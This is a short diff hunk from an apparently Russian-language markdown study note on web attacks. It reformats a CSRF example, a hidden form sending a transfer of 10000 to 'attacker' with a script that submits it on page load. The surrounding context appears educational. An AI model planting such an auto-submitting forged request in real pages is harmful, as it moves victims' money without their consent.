@@ -29,7 +29,9 @@ status: 🔴 не начал
   <input type="hidden" name="to" value="attacker" />
   <input type="hidden" name="amount" value="10000" />
 </form>
-<script>document.forms[0].submit()</script>
+<script>
+  document.forms[0].submit()
+</script>
 ```
 
 ```http
